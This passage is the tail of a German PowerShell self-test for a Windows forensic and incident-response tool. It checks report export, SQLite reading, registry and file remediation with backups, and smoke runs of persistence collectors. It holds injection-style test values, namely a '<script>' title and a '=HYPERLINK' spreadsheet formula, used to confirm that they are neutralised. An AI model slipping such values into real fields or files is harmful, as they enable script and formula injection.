+        $m.Success -and $s.Count -eq 1 -and [Convert]::ToBase64String($sha.ComputeHash([Text.Encoding]::UTF8.GetBytes($s[0].Groups[1].Value))) -eq $m.Groups[1].Value
+    }
+    Assert-B3n 'JSON: gueltig, Zeiten als ISO 8601' {
+        $j = [IO.File]::ReadAllText($paths.Json) | ConvertFrom-Json
+        $j.Meta.StartedUtc -match '^\d{4}-\d\d-\d\dT\d\d:\d\d:\d\d' -and @($j.Findings).Count -eq $arts.Count -and $j.Verdict.Recommendation.Level -eq 'Neuaufsetzen'
+    }
+    Assert-B3n 'CSV: Formel-Injektion entschaerft' {
+        $rows = @(Import-Csv -LiteralPath $paths.Csv -Delimiter ';')
+        $rows.Count -ge 3 -and @($rows | Where-Object { $_.Titel -like '<script>*' }).Count -eq 1 -and @($rows | Where-Object { $_.Titel -match '^=' }).Count -eq 0 -and
+        (ConvertTo-B3nCsvSafe '=HYPERLINK("x")') -eq "'=HYPERLINK(""x"")"
+    }
+
+    # ===================================================================================== SQLite (winsqlite3.dll)
+    Assert-B3n 'SQLite: Typen INTEGER/TEXT/BLOB/REAL/NULL' {
+        $db = Join-Path $tmp 'test.sqlite'
+        $null = [B3nHunt.Native]::SqliteQueryCreate($db, 'CREATE TABLE t(a INTEGER, b TEXT, c BLOB, d REAL)')
+        $null = [B3nHunt.Native]::SqliteQuery($db, "INSERT INTO t VALUES(5, 'x''y', X'0102', 1.5)")
+        $tbl = [B3nHunt.Native]::SqliteQuery($db, 'SELECT a, b, c, d, NULL AS a FROM t')
+        $r = $tbl.Rows[0]
+        $tbl.Rows.Count -eq 1 -and $r['a'] -is [long] -and $r['a'] -eq 5 -and $r['b'] -eq "x'y" -and ($r['c'] -is [byte[]]) -and $r['c'].Length -eq 2 -and
+        $r['d'] -eq 1.5 -and $tbl.Columns.Count -eq 5
+    }
+
+    # ===================================================================================== Bereinigung (nur eigener Benutzer/TEMP)
+    $sid = [Security.Principal.WindowsIdentity]::GetCurrent().User.Value
+    $self = [pscustomobject]@{ Sid = $sid; User = $env:USERNAME; ProfilePath = $env:USERPROFILE; Root = $sid; ClassesRoot = "$($sid)_Classes"; HiveFile = $null; ClassesFile = $null; Mode = 'Live'; Note = ''; IsSystem = $false }
+    $sub = 'Software\B3nHuntSelftest_' + [guid]::NewGuid().ToString('N').Substring(0, 6)
+    $backupDir = Join-Path $tmp 'backup'
+    try {
+        $null = New-Item -Path "HKCU:\$sub" -Force
+        $null = New-ItemProperty -Path "HKCU:\$sub" -Name 'Evil' -Value 'C:\x\evil.exe' -PropertyType String
+        $null = New-ItemProperty -Path "HKCU:\$sub" -Name 'Num' -Value 1 -PropertyType DWord
+        Assert-B3n 'Bereinigung: Registry-Wert loeschen mit .reg-Sicherung' {
+            $r = & $script:B3nRemediationAction (New-B3nRegHint -Type RegistryValueDelete -Hive HKU -UserEntry $self -SubPath $sub -ValueName 'Evil') $backupDir
+            $r.Result -eq 'Erledigt' -and (Test-Path -LiteralPath $r.Backup) -and $null -eq (Get-ItemProperty -Path "HKCU:\$sub" -Name 'Evil' -ErrorAction SilentlyContinue) -and
+            ([IO.File]::ReadAllText($r.Backup) -match 'evil\.exe')
+        }
+        Assert-B3n 'Bereinigung: Wert setzen behaelt REG_DWORD bei' {
+            $r = & $script:B3nRemediationAction (New-B3nRegHint -Type RegistryValueSet -Hive HKU -UserEntry $self -SubPath $sub -ValueName 'Num' -Data 0) $backupDir
+            $k = (Get-Item -Path "HKCU:\$sub")
+            $r.Result -eq 'Erledigt' -and $k.GetValue('Num') -eq 0 -and $k.GetValueKind('Num') -eq [Microsoft.Win32.RegistryValueKind]::DWord
+        }
+        Assert-B3n 'Bereinigung: Schluessel loeschen mit Sicherung' {
+            $r = & $script:B3nRemediationAction (New-B3nRegHint -Type RegistryKeyDelete -Hive HKU -UserEntry $self -SubPath $sub) $backupDir
+            $r.Result -eq 'Erledigt' -and -not (Test-Path -LiteralPath "HKCU:\$sub") -and (Test-Path -LiteralPath $r.Backup)
+        }
+    }
+    finally { if (Test-Path -LiteralPath "HKCU:\$sub") { Remove-Item -LiteralPath "HKCU:\$sub" -Recurse -Force } }
+    Assert-B3n 'Bereinigung: Datei in Quarantaene verschieben' {
+        $f = Join-Path $tmp 'quarantine-me.exe'
+        [IO.File]::WriteAllText($f, 'MZ dummy')
+        $r = & $script:B3nRemediationAction ([pscustomobject]@{ Type = 'FileQuarantine'; Path = $f }) $backupDir
+        $r.Result -eq 'Erledigt' -and -not (Test-Path -LiteralPath $f) -and (Test-Path -LiteralPath $r.Backup) -and (Test-Path -LiteralPath "$($r.Backup).json")
+    }
+
+    # ===================================================================================== Rauchtest der Sammelfunktionen (nur lesend)
+    if ($RunCollectorSmoke) {
+        Write-Host ''
+        Write-Host '--- Rauchtest Sammelfunktionen (ohne Adminrechte sind einige Quellen gesperrt; gesucht werden Programmfehler) ---' -ForegroundColor Cyan
+        $script:B3nUsers = @($self)
+        Initialize-B3nTarget
+        $errBefore = $Error.Count
+        $checks = 'Get-B3nFileSweep', 'Get-B3nPrefetch', 'Get-B3nAmcache', 'Get-B3nShimcache', 'Get-B3nUserAssist', 'Get-B3nBam', 'Get-B3nRecentDocs', 'Get-B3nRecentLnk',
+        'Get-B3nJumpLists', 'Get-B3nProcessEvents', 'Get-B3nPowerShellEvents', 'Get-B3nDefenderDetections', 'Get-B3nMsiEvents', 'Get-B3nPsHistory', 'Get-B3nBrowserDownloads',
+        'Get-B3nRunKeys', 'Get-B3nWinlogonIfeo', 'Get-B3nActiveSetup', 'Get-B3nShellExtensions', 'Get-B3nComHijack', 'Get-B3nSensitiveDlls', 'Get-B3nStartupFolders',
+        'Get-B3nScheduledTasks', 'Get-B3nServices', 'Get-B3nWmiPersistence', 'Get-B3nBrowserExtensions', 'Get-B3nGpoScripts', 'Get-B3nBitsJobs', 'Get-B3nOfficePersistence',
+        'Get-B3nProcesses', 'Get-B3nAccountChanges', 'Get-B3nNetworkConfig', 'Get-B3nSecurityConfig', 'Get-B3nPersistenceEvents'
+        foreach ($c in $checks) { Invoke-B3nCheck -Name $c -Area 'Smoke' -Script ([scriptblock]::Create($c)) }
+        $bugPattern = 'not recognized|nicht als Name|null-valued|NULL-Wert|Cannot index|Indizierung|Method invocation|Methodenaufruf|parameter cannot be found|Parameter.*nicht gefunden|Cannot bind|Cannot convert|kann nicht konvertiert|op_|does not contain a method|enthaelt keine Methode|ParameterBindingException|PropertyNotFound|Unexpected token|berladung|overload|Illegal|ungueltige Zeichen|invalid characters'
+        foreach ($cv in $script:B3nCoverage) {
+            $color = switch ($cv.Status) { 'OK' { 'Green' } 'Error' { 'Red' } default { 'Yellow' } }
+            Write-Host ("  {0,-28} {1,-12} {2,6}  {3}" -f $cv.Check, $cv.Status, $cv.Count, ([string]$cv.Message).Substring(0, [Math]::Min(150, ([string]$cv.Message).Length))) -ForegroundColor $color
+        }
+        $codeErrors = @($script:B3nCoverage | Where-Object { $_.Status -eq 'Error' -and $_.Message -match $bugPattern })
+        # $Error enthaelt auch bewusst abgefangene Ausnahmen; nicht abgefangene beenden den Check (=> Coverage 'Error').
+        # Hier daher nur nicht-beendende Aufruffehler (falsche Parameter / unbekannte Befehle).
+        $streamErrors = @($Error | Select-Object -First ($Error.Count - $errBefore) | Where-Object { $_.FullyQualifiedErrorId -match 'ParameterBinding|CommandNotFound|ParameterArgumentValidation|NamedParameterNotFound' })
+        foreach ($e in $streamErrors | Select-Object -First 10) { Write-Host "  Fehlerstrom: $($e.ToString()) @ $($e.InvocationInfo.PositionMessage)" -ForegroundColor Red }
+        Assert-B3n 'Rauchtest: keine Programmfehler in Sammelfunktionen' { if ($codeErrors.Count -or $streamErrors.Count) { throw (@($codeErrors | ForEach-Object { "$($_.Check): $($_.Message)" }) + @($streamErrors | ForEach-Object { $_.ToString() }) | Select-Object -First 5) -join ' || ' }; $true }
+
+        $envFacts = Get-B3nEnvironmentFacts
+        $smoke = [pscustomobject]@{
+            Meta        = [pscustomobject]@{ ComputerName = $env:COMPUTERNAME; CollectedBy = 'selftest'; StartedUtc = $now; FinishedUtc = [DateTime]::UtcNow; ToolVersion = $script:B3nVersion; PSVersion = '5.1'
+                WindowStart = $script:B3nCfg.WindowStartUtc; WindowEnd = $script:B3nCfg.WindowEndUtc; AlertTimeUtc = $script:B3nCfg.AlertTimeUtc; TargetUser = '' }
+            Target      = $script:B3nTarget; Environment = $envFacts; Users = @($self); Artifacts = $script:B3nArtifacts.ToArray(); Coverage = $script:B3nCoverage.ToArray(); Log = $script:B3nLogLines.ToArray()
+        }
+        Assert-B3n "Rauchtest: Analyse und Bericht ueber $($smoke.Artifacts.Count) echte Artefakte" {
+            $sa = Invoke-B3nAnalysis -Collection $smoke -Allowlist $allow
+            $sp = Export-B3nReport -Collection $smoke -Analysis $sa -OutputDirectory (Join-Path $tmp 'smoke') -Csv
+            Write-Host "  Rauchtest-Bericht: Kritisch $($sa.Counts.Kritisch), Verdaechtig $($sa.Counts.Verdaechtig), Info $($sa.Counts.Info) -> $($sp.Html)" -ForegroundColor Cyan
+            $global:B3nSmokeAnalysis = $sa
+            (Test-Path -LiteralPath $sp.Html) -and (Test-Path -LiteralPath $sp.Json) -and $null -ne ([IO.File]::ReadAllText($sp.Json) | ConvertFrom-Json)
+        }
+    }
+}
+catch {
+    # Abbruch ausserhalb eines Assert-B3n darf nicht als "alles gruen" enden.
+    $results.Add([pscustomobject]@{ Test = 'Testlauf abgebrochen'; Ok = $false; Message = "$($_.Exception.Message) @ $($_.InvocationInfo.PositionMessage)" })
+    Write-Host "[FAIL] Testlauf abgebrochen - $($_.Exception.Message)" -ForegroundColor Red
+}
+finally {
+    foreach ($m in @($script:B3nMounted)) { Dismount-B3nHive -Mount $m }
+}
+
+$fail = @($results | Where-Object { -not $_.Ok })
+Write-Host ''
+Write-Host ("Ergebnis: {0} Tests, {1} fehlgeschlagen. Testdaten: {2}" -f $results.Count, $fail.Count, $tmp) -ForegroundColor $(if ($fail.Count) { 'Red' } else { 'Green' })
+if ($fail.Count) { exit 1 } else { exit 0 }
